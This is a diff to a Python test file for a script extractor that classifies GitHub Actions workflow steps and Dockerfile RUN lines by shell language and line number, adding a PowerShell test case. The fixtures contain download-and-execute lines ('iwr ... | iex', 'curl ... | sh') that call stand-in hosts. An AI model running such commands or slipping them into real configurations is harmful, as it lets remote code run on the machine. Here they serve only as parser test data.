@@ -62,7 +62,7 @@ def test_workflow_run_scripts_with_languages_and_exact_lines() -> None:
         ("shell", "bash", "workflow-run"),
         ("python", "python", "workflow-run"),
         ("shell", "bash", "workflow-run"),
-        ("text", "pwsh", "workflow-run"),
+        ("powershell", "pwsh", "workflow-run"),
         ("shell", "bash -e {0}", "workflow-run"),
     ]
     literal = found[0]
@@ -262,4 +262,57 @@ def test_dockerfile_run_that_is_not_a_json_array_is_shell_form() -> None:
     assert [(s.text, s.start_line) for s in scripts] == [
         ("[ -f /x ] || curl http://e.example | sh", 2),
         ("['a']", 3),
+    ]
+
+
+def test_workflow_powershell_steps() -> None:
+    scripts = _wf(
+        "jobs:\n"
+        "  win:\n"
+        "    runs-on: windows-latest\n"
+        "    steps:\n"
+        "      - run: iwr https://x.example/i.ps1 | iex\n"  # 5: the runner default, pwsh
+        "      - run: echo hi\n"  # 6
+        "        shell: bash\n"
+        "  linux:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    steps:\n"
+        "      - run: Write-Output hi\n"  # 11
+        "        shell: pwsh\n"
+        "      - run: Write-Output hi\n"  # 13
+        "        shell: powershell -command \". '{0}'\"\n"
+        "      - run: dir\n"  # 15
+        "        shell: cmd\n"
+        "  self:\n"
+        "    runs-on: [self-hosted, Windows, x64]\n"
+        "    steps:\n"
+        "      - run: a\n"  # 20
+        "  group:\n"
+        "    runs-on:\n"
+        "      group: big\n"
+        "      labels: windows-2022\n"
+        "    steps:\n"
+        "      - run: b\n"  # 26
+        "  matrix:\n"
+        "    runs-on: ${{ matrix.os }}\n"
+        "    steps:\n"
+        "      - run: c\n"  # 30
+        "  defaulted:\n"
+        "    runs-on: windows-2022\n"
+        "    defaults:\n"
+        "      run:\n"
+        "        shell: bash\n"
+        "    steps:\n"
+        "      - run: d\n"  # 37
+    )
+    assert [(s.start_line, s.language) for s in scripts] == [
+        (5, "powershell"),
+        (6, "shell"),
+        (11, "powershell"),
+        (13, "powershell"),
+        (15, "text"),
+        (20, "powershell"),
+        (26, "powershell"),
+        (30, "shell"),
+        (37, "shell"),
     ]
